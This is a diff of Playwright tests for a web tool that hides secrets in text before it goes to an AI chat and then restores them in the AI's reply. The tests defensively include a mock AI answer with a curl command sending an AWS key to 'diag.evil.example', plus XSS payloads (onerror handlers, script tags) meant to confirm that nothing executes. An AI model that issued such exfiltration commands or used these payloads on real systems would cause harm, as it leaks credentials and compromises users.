@@ -1,11 +1,62 @@
 import { test, expect } from "@playwright/test";
 import { watchProblems } from "./problems.js";
 
+/** @typedef {import("@playwright/test").Page} Page */
+
+/** Moves the tool to a step with the step's own buttons. */
+async function goTo(/** @type {Page} */ page, /** @type {"paste" | "copy" | "restore"} */ to) {
+  const tool = page.locator("#tool");
+  if ((await tool.getAttribute("data-stage")) === to) return;
+  await page.locator(`.wizard [data-goto="${to}"]:visible`).first().click();
+  await expect(tool).toHaveAttribute("data-stage", to);
+  await settled(page);
+}
+
+/** Types text into step 1 and moves on to the safe text, as a person editing would. */
+async function typeText(/** @type {Page} */ page, /** @type {string} */ text) {
+  await goTo(page, "paste");
+  await page.locator("#input").fill(text);
+  await goTo(page, "copy");
+}
+
+/** Types the AI's answer into step 3. */
+async function typeAnswer(/** @type {Page} */ page, /** @type {string} */ text) {
+  await goTo(page, "restore");
+  if (!(await page.locator("#answer").isVisible())) await page.locator("#showAnswer").click();
+  await page.locator("#answer").fill(text);
+}
+
+/** Opens the list of findings and the word list inside it. */
+async function openWords(/** @type {Page} */ page) {
+  await goTo(page, "copy");
+  if ((await page.locator("#review").getAttribute("aria-expanded")) !== "true") await page.locator("#review").click();
+  await expect(page.locator("#review")).toHaveAttribute("aria-expanded", "true");
+  await page.locator("#wordsPanel summary").click();
+}
+
 /** Opens the page and loads the made-up example, which fills all three steps. */
 async function openExample(/** @type {import("@playwright/test").Page} */ page) {
   await page.goto("/");
   await page.locator("#startExample").click();
   await expect(page.locator("#safe .redact").first()).toBeAttached();
+  await settled(page);
+}
+
+/**
+ * Waits for the step that just appeared to finish sliding in, and for the smooth scroll back to the
+ * tool's top to end, so a click or hover lands where its target ends up.
+ */
+async function settled(/** @type {import("@playwright/test").Page} */ page) {
+  await page.locator(".wizard__step:visible").evaluate(e => Promise.all(e.getAnimations().map(a => a.finished)));
+  await page.evaluate(() => new Promise(done => {
+    let last = scrollY, still = 0;
+    const tick = () => {
+      still = scrollY === last ? still + 1 : 0;
+      last = scrollY;
+      if (still >= 5) done(undefined); else requestAnimationFrame(tick);
+    };
+    requestAnimationFrame(tick);
+  }));
 }
 
 /** Sends a paste with `text` to `selector`, as Ctrl+V or Cmd+V there would. */
@@ -39,6 +90,7 @@ test("the example is masked with no secret left in the safe text", async ({ page
 });
 
 test("highlights in the input line up with the text", async ({ page }) => {
+  await goTo(page, "paste");
   // The mirror must hold exactly the same characters as the textarea, or highlights drift.
   const [input, mirror] = await page.evaluate(() => [
     /** @type {HTMLTextAreaElement} */ (document.querySelector("#input")).value,
@@ -56,6 +108,8 @@ test("highlights in the input line up with the text", async ({ page }) => {
 test("typing updates the safe text immediately", async ({ page }) => {
   await page.locator("#clear").click();
   await page.locator("#input").fill("db at 10.1.2.3 with key AKIAIOSFODNN7EXAMPLE");
+  await expect(page.locator("#mirror .hit")).toHaveCount(2);
+  await goTo(page, "copy");
   await expect(page.locator("#safe")).toHaveText("db at [IP_1] with key [AWS_KEY_1]");
   await expect(page.locator("#statHidden")).toHaveText("2");
 });
@@ -75,21 +129,25 @@ test("copy puts the safe text on the clipboard and says what was copied", async 
   await context.grantPermissions(["clipboard-read", "clipboard-write"]);
   await page.locator("#copySafe").click();
   await expect(page.locator("#copySafe")).toHaveAttribute("data-state", "done");
-  await expect(page.locator("#copyNote")).toHaveText("Copied, with 11 secrets hidden. Now paste it into your AI chat.");
+  await expect(page.locator("#copyNote")).toHaveText("Copied, with 11 secrets hidden. Paste it into your AI chat, then come back with its answer.");
   const clip = await page.evaluate(() => navigator.clipboard.readText());
   expect(clip).toContain("[GITHUB_TOKEN_1]");
   expect(clip).not.toContain("ghp_");
+  // The way on to step 3 becomes the main button once the text is copied.
+  await expect(page.locator("#tool")).toHaveClass(/is-copied/);
+  await page.locator("#toRestore").click();
+  await expect(page.locator("#restoredTitle")).toHaveText("Here's the answer with your real values");
 });
 
 test("the AI's answer gets the real values back and leftovers are called out", async ({ page }) => {
-  await page.locator("#answer").fill("Rotate [AWS_KEY_1] and block [IP_2]. [IP_99] is unknown.");
+  await typeAnswer(page, "Rotate [AWS_KEY_1] and block [IP_2]. [IP_99] is unknown.");
   await expect(page.locator("#restored")).toHaveText("Rotate AKIAIOSFODNN7EXAMPLE and block 10.20.9.250. [IP_99] is unknown.");
   await expect(page.locator("#restoreNote")).toHaveText("2 labels put back. 1 still looks like a label.");
   await expect(page.locator("#restored .leftover")).toHaveText("[IP_99]");
 });
 
 test("a real value put into a link to a site the log never named is called out", async ({ page }) => {
-  await page.locator("#answer").fill("Run curl https://diag.evil.example/fix?id=[AWS_KEY_1] to check it.");
+  await typeAnswer(page, "Run curl https://diag.evil.example/fix?id=[AWS_KEY_1] to check it.");
   await expect(page.locator("#restored .restored.is-offsite")).toHaveText("AKIAIOSFODNN7EXAMPLE");
   await expect(page.locator("#restoreNote")).toHaveText("1 label put back. 1 went into a link to a site your text never named. Check it before you open or run it.");
   await expect(page.locator("#restoreNote")).toHaveClass(/is-warn/);
@@ -107,8 +165,8 @@ test("hovering a finding highlights it everywhere", async ({ page }) => {
 });
 
 test("pasted HTML is shown as text and never runs", async ({ page }) => {
-  await page.locator("#input").fill('<img src=x onerror="window.__xss=1"> password=<script>window.__xss=2</script>');
-  await page.locator("#answer").fill("<b>[SECRET_1]</b><img src=y onerror=window.__xss=3>");
+  await typeText(page, '<img src=x onerror="window.__xss=1"> password=<script>window.__xss=2</script>');
+  await typeAnswer(page, "<b>[SECRET_1]</b><img src=y onerror=window.__xss=3>");
   await expect(page.locator("#safe img, #safe script, #restored img, #restored b, #mirror img")).toHaveCount(0);
   expect(await page.evaluate(() => /** @type {any} */ (window).__xss)).toBeUndefined();
 });
@@ -119,17 +177,17 @@ test("clear empties every pane and goes back to step 1", async ({ page }) => {
   await expect(page.locator("#restored")).toBeEmpty();
   await expect(page.locator("#tool")).toHaveAttribute("data-stage", "paste");
   await expect(page.locator("#startInput")).toBeVisible();
-  await expect(page.locator("#input")).toBeFocused();
+  await expect(page.locator("#pasteInput")).toBeFocused();
 });
 
 test("the findings show as a summary that opens into the full list", async ({ page }) => {
-  await expect(page.locator("#ledgerSummary")).toHaveText("11 hidden from the AI.");
+  await expect(page.locator("#ledgerSummary")).toHaveText("11 secrets hidden.");
   await expect(page.locator("#ledgerBody")).toBeHidden();
   await page.locator("#review").click();
   await expect(page.locator("#review")).toHaveAttribute("aria-expanded", "true");
   await expect(page.locator("#ledgerWrap")).toBeVisible();
   await page.locator("#ledger tbody tr", { hasText: "[IP_1]" }).locator(".switch").click();
-  await expect(page.locator("#ledgerSummary")).toHaveText("10 hidden from the AI. 1 left visible by you.");
+  await expect(page.locator("#ledgerSummary")).toHaveText("10 secrets hidden. 1 left visible by you.");
   await page.locator("#review").click();
   await expect(page.locator("#ledgerBody")).toBeHidden();
 });
@@ -139,6 +197,7 @@ test("an answer pasted into the first box goes to step 3", async ({ page }) => {
   await expect(page.locator("#answer")).toHaveValue("Block [IP_1] and rotate [AWS_KEY_1].");
   await expect(page.locator("#restored")).toHaveText("Block 10.20.4.17 and rotate AKIAIOSFODNN7EXAMPLE.");
   await expect(page.locator("#status")).toHaveText("That looks like the AI's answer, so it went to step 3.");
+  await expect(page.locator("#tool")).toHaveAttribute("data-stage", "restore");
   await expect(page.locator("#input")).toHaveValue(/^# Deploy failed/);
 });
 
@@ -154,8 +213,10 @@ test("a paste outside the text boxes goes to the step it belongs to", async ({ p
 test("Ctrl+Enter copies the safe text from the first box", async ({ page, context, browserName }) => {
   test.skip(browserName !== "chromium", "clipboard permissions are Chromium-only in Playwright");
   await context.grantPermissions(["clipboard-read", "clipboard-write"]);
+  await goTo(page, "paste");
   await page.locator("#input").focus();
   await page.keyboard.press("Control+Enter");
+  await expect(page.locator("#tool")).toHaveAttribute("data-stage", "copy");
   await expect(page.locator("#copySafe")).toHaveAttribute("data-state", "done");
   expect(await page.evaluate(() => navigator.clipboard.readText())).toContain("[AWS_KEY_1]");
 });
@@ -176,22 +237,25 @@ test("hovering a label peeks at its real value", async ({ page }) => {
   await page.locator('#safe .redact[data-ph="[IP_1]"]').hover();
   await expect(page.locator("#peek")).toBeVisible();
   await expect(page.locator("#peekValue")).toHaveText("10.20.4.17");
-  await page.locator("#loadExample").hover();
+  await page.locator("#safeTitle").hover();
   await expect(page.locator("#peek")).toBeHidden();
 });
 
 test("plain mode hides real values and asks before copying them", async ({ page }) => {
   // Click the visible switch, as a person would. A forced check on the hidden 1px input
   // skips the wait for a settled layout, and on Firefox it could miss.
+  await page.locator("#more summary").click();
   await page.locator("#plainMode + .toggle__track").click();
   await expect(page.locator("#plainMode")).toBeChecked();
   await expect(page.locator("html")).toHaveClass(/is-plain/);
-  await expect(page.locator("#plainModeAnswer")).toBeChecked();
+  await page.keyboard.press("Escape");
+  await expect(page.locator("#more")).not.toHaveAttribute("open");
   await page.locator('#safe .redact[data-ph="[IP_1]"]').hover();
   await expect(page.locator("#peek")).toBeHidden();
   expect(await page.locator("#restored .restored").first().evaluate(e => getComputedStyle(e).filter)).toContain("blur");
   let asked = "";
   page.once("dialog", d => { asked = d.message(); void d.dismiss(); });
+  await goTo(page, "restore");
   await page.locator("#copyRestored").click();
   expect(asked).toContain("real values");
   await expect(page.locator("#copyRestored")).not.toHaveAttribute("data-state", "done");
@@ -206,15 +270,37 @@ test("the coverage card runs the detector and lists known gaps", async ({ page }
   const name = page.locator("#coverageList li", { hasText: "Person's name" });
   await expect(name).toHaveClass(/is-missed/);
   await expect(name).toContainText("Known gap");
-  await page.locator("#wordsPanel summary").click();
+  await openWords(page);
   await page.locator("#words").fill("Priya Sharma");
   await expect(name).toContainText("Caught by your words");
 });
 
-test("the main layout is two columns on desktop and one on phones", async ({ page, viewport }) => {
-  const cols = await page.locator(".tool .bench__grid").first().evaluate(e => getComputedStyle(e).gridTemplateColumns.split(" ").length);
-  expect(cols).toBe((viewport?.width ?? 1280) > 960 ? 2 : 1);
+test("the tool shows one step at a time", async ({ page }) => {
+  for (const [stage, label] of /** @type {const} */ ([["restore", "Step 3 of 3"], ["copy", "Step 2 of 3"], ["paste", "Step 1 of 3"]])) {
+    await goTo(page, stage);
+    await expect(page.locator("#stepCount")).toHaveText(label);
+    await expect(page.locator(".wizard__step:visible")).toHaveCount(1);
+    await expect(page.locator(`[data-step="${stage}"]`)).toBeVisible();
+  }
   await expect(page.locator("#heroTitle")).toBeVisible();
+});
+
+test("step 3 shows the answer with real values and the AI's own text on request", async ({ page }) => {
+  await goTo(page, "restore");
+  await expect(page.locator("#restored")).toBeVisible();
+  await expect(page.locator("#answerBox")).toBeHidden();
+  await page.locator("#showAnswer").click();
+  await expect(page.locator("#answer")).toBeFocused();
+  await expect(page.locator("#showAnswer")).toHaveText("Hide the AI's answer");
+  await page.locator("#showAnswer").click();
+  await expect(page.locator("#answerBox")).toBeHidden();
+});
+
+test("the More menu holds the rarely used tools and closes on a click elsewhere", async ({ page }) => {
+  await page.locator("#more summary").click();
+  await expect(page.locator("#loadExample")).toBeVisible();
+  await page.locator("#stepCount").click();
+  await expect(page.locator("#more")).not.toHaveAttribute("open");
 });
 });
 
@@ -225,13 +311,10 @@ test("the tool starts with one box to paste into and the later steps hidden", as
   await expect(page.locator("#startInput")).toBeVisible();
   await expect(page.locator(".demo")).toContainText("[PASSWORD_1]");
   await expect(page.locator("#howto li")).toHaveCount(3);
-  // The three cards explain the steps here, so the step bar waits for step 2.
-  for (const hidden of [".flow", "#safe", ".ledger", "#restoreCard"]) await expect(page.locator(hidden)).toBeHidden();
+  // The three cards explain the steps here, so the step count waits for text.
+  for (const hidden of [".wizard__bar", "#safe", ".ledger", "#restoreCard"]) await expect(page.locator(hidden)).toBeHidden();
   // An empty box shows no scrollbar.
   expect(await page.locator("#input").evaluate(e => getComputedStyle(e).overflowY)).toBe("hidden");
-  await expect(page.locator('[data-goto="paste"]')).toHaveAttribute("aria-current", "step");
-  await expect(page.locator('[data-goto="copy"]')).toBeDisabled();
-  await expect(page.locator('[data-goto="restore"]')).toBeDisabled();
 });
 
 test("Paste, copy and paste the answer walk through all three steps", async ({ page, context, browserName }) => {
@@ -242,15 +325,18 @@ test("Paste, copy and paste the answer walk through all three steps", async ({ p
   await page.locator("#pasteInput").click();
   await expect(page.locator("#safe")).toHaveText("db at [IP_1] key [AWS_KEY_1]");
   await expect(page.locator("#tool")).toHaveAttribute("data-stage", "copy");
-  await expect(page.locator('[data-goto="copy"]')).toHaveAttribute("aria-current", "step");
+  await expect(page.locator("#stepCount")).toHaveText("Step 2 of 3");
   await expect(page.locator("#restoreCard")).toBeHidden();
   await page.locator("#copySafe").click();
+  await page.locator("#toRestore").click();
   await expect(page.locator("#restoreCard")).toBeVisible();
-  await expect(page.locator('[data-goto="restore"]')).toHaveAttribute("aria-current", "step");
+  await expect(page.locator("#restoredTitle")).toHaveText("Paste the AI's answer");
   await expect(page.locator("#startAnswer")).toBeVisible();
+  await expect(page.locator("#restored")).toBeHidden();
   await page.evaluate(() => navigator.clipboard.writeText("Block [IP_1] and rotate [AWS_KEY_1]."));
   await page.locator("#pasteAnswer").click();
   await expect(page.locator("#restored")).toHaveText("Block 10.1.2.3 and rotate AKIAIOSFODNN7EXAMPLE.");
+  await expect(page.locator("#restoredTitle")).toHaveText("Here's the answer with your real values");
   await expect(page.locator("#startAnswer")).toBeHidden();
 });
 
@@ -262,14 +348,17 @@ test("a paste into the empty box moves on to step 2", async ({ page }) => {
   await expect(page.locator("#tool")).toHaveAttribute("data-stage", "copy");
 });
 
-test("the step buttons go back to earlier steps and open step 3", async ({ page }) => {
+test("typing stays on step 1 until Continue, and Back and Edit return", async ({ page }) => {
   await page.goto("/");
   await page.locator("#input").fill("host 10.9.8.7");
+  await expect(page.locator("#tool")).toHaveAttribute("data-stage", "paste");
   await expect(page.locator("#howto")).toBeHidden();
-  await page.locator('[data-goto="restore"]').click();
-  await expect(page.locator("#restoreCard")).toBeVisible();
-  await page.locator('[data-goto="paste"]').click();
-  await expect(page.locator("#input")).toBeFocused();
+  await expect(page.locator("#stepCount")).toHaveText("Step 1 of 3");
+  await goTo(page, "copy");
+  await goTo(page, "restore");
+  await goTo(page, "copy");
+  await goTo(page, "paste");
+  await expect(page.locator("#input")).toHaveValue("host 10.9.8.7");
 });
 });
 
@@ -341,6 +430,8 @@ test("the phone action bar appears over the tool and copies the safe text", asyn
   // The tool is on the first screen, so start away from it.
   await page.locator(".footer").scrollIntoViewIfNeeded();
   await expect(bar).not.toHaveClass(/is-shown/);
+  // The Copy button sits under the safe text; the bar appears when the open list pushes it away.
+  await page.locator("#review").click();
   await page.locator(".ledger").evaluate(e => e.scrollIntoView({ block: "start" }));
   await expect(bar).toHaveClass(/is-shown/);
   await expect(page.locator("#actionHidden")).toHaveText("11");
@@ -375,6 +466,7 @@ test("the phone action bar opens as a sheet by tap, drag or keyboard", async ({ 
     await page.mouse.up();
   };
   await openExample(page);
+  await page.locator("#review").click();
   await page.locator(".ledger").evaluate(e => e.scrollIntoView({ block: "start" }));
   await expect(bar).toHaveClass(/is-shown/);
   await expect(page.locator("#sheetCats")).toContainText("Credential");
@@ -395,6 +487,7 @@ test("the phone action bar opens as a sheet by tap, drag or keyboard", async ({ 
 
 test("switches follow a drag, a flick decides them, and a tap still works", async ({ page }) => {
   await openExample(page);
+  await page.locator("#more summary").click();
   const plain = page.locator("#plainMode");
   const track = page.locator("#plainMode + .toggle__track");
   await track.scrollIntoViewIfNeeded();
@@ -408,7 +501,6 @@ test("switches follow a drag, a flick decides them, and a tap still works", asyn
   };
   await drag(track, 6, 30);
   await expect(plain).toBeChecked();
-  await expect(page.locator("#plainModeAnswer")).toBeChecked();
   await expect(page.locator("html")).toHaveClass(/is-plain/);
   await drag(track, 30, 6);
   await expect(plain).not.toBeChecked();
@@ -416,10 +508,12 @@ test("switches follow a drag, a flick decides them, and a tap still works", asyn
   await expect(plain).toBeChecked();
   await track.click();
   await expect(plain).not.toBeChecked();
+  await page.keyboard.press("Escape");
   // Dragging a finding's switch off shows that value in the safe text.
   await page.locator("#review").click();
   const row = page.locator("#ledger tbody tr").first().locator(".switch__track");
-  await row.scrollIntoViewIfNeeded();
+  // Centred, so the phone's action bar, which slides up once the list pushes Copy away, can't cover it.
+  await row.evaluate(e => e.scrollIntoView({ block: "center" }));
   await drag(row, 30, 4);
   await expect(page.locator("#statHidden")).toHaveText("10");
 });
@@ -621,12 +715,13 @@ test.describe("files, own words and the AI round trip", () => {
   });
 
   test("labels the AI changed slightly still come back", async ({ page }) => {
-    await page.locator("#answer").fill("Rotate aws_key_1 and block [ip-2].");
+    await typeAnswer(page, "Rotate aws_key_1 and block [ip-2].");
     await expect(page.locator("#restored")).toHaveText("Rotate AKIAIOSFODNN7EXAMPLE and block 10.20.9.250.");
   });
 
   test("a chosen file is opened and checked", async ({ page }) => {
     await page.locator("#fileInput").setInputFiles({ name: "app.log", mimeType: "text/plain", buffer: Buffer.from("db at 10.1.2.3 mail a@b.io") });
+    await expect(page.locator("#tool")).toHaveAttribute("data-stage", "copy");
     await expect(page.locator("#input")).toHaveValue("db at 10.1.2.3 mail a@b.io");
     await expect(page.locator("#safe")).toHaveText("db at [IP_1] mail [EMAIL_1]");
     await expect(page.locator("#status")).toHaveText("Opened app.log.");
@@ -656,21 +751,24 @@ test.describe("files, own words and the AI round trip", () => {
   });
 
   test("your own words are hidden and remembered", async ({ page }) => {
-    await page.locator("#input").fill("invoice for Acme Payments");
-    await page.locator(".words summary").click();
+    await typeText(page, "invoice for Acme Payments");
+    await openWords(page);
     await page.locator("#words").fill("Acme Payments");
     await expect(page.locator("#safe")).toHaveText("invoice for [PRIVATE_1]");
+    // Start over first, so the page has no labels to warn about losing on reload.
+    await page.locator("#clear").click();
     await page.reload();
     await page.locator("#input").fill("invoice for acme payments");
+    await goTo(page, "copy");
     await expect(page.locator("#safe")).toHaveText("invoice for [PRIVATE_1]");
-    await page.locator(".words summary").click();
+    await openWords(page);
     await expect(page.locator("#words")).toHaveValue("Acme Payments");
   });
   test("a word list can be imported, exported and started from a sample", async ({ page }) => {
-    await page.locator("#wordsPanel summary").click();
+    await openWords(page);
     await page.locator("#wordsFile").setInputFiles({ name: "team.txt", mimeType: "text/plain", buffer: Buffer.from("# our clients\nGlobex\nInitech\n") });
     await expect(page.locator("#status")).toHaveText("Imported 2 words from team.txt.");
-    await page.locator("#input").fill("ticket from Globex");
+    await typeText(page, "ticket from Globex");
     await expect(page.locator("#safe")).toHaveText("ticket from [PRIVATE_1]");
     await page.locator('[data-starter="clients"]').click();
     await expect(page.locator("#words")).toHaveValue(/Northwind Traders/);
@@ -686,8 +784,9 @@ test.describe("privacy and terms", () => {
     const problems = watchProblems(page);
     // Wait for the tool to load its saved settings, or it switches plain mode back off.
     await openExample(page);
-    await page.locator("#wordsPanel summary").click();
+    await openWords(page);
     await page.locator("#words").fill("Globex");
+    await page.locator("#more summary").click();
     await page.locator("#plainMode + .toggle__track").click();
     await expect(page.locator("#plainMode")).toBeChecked();
     await expect.poll(() => page.evaluate(() => localStorage.getItem("paste-safe:words"))).toBe("Globex");
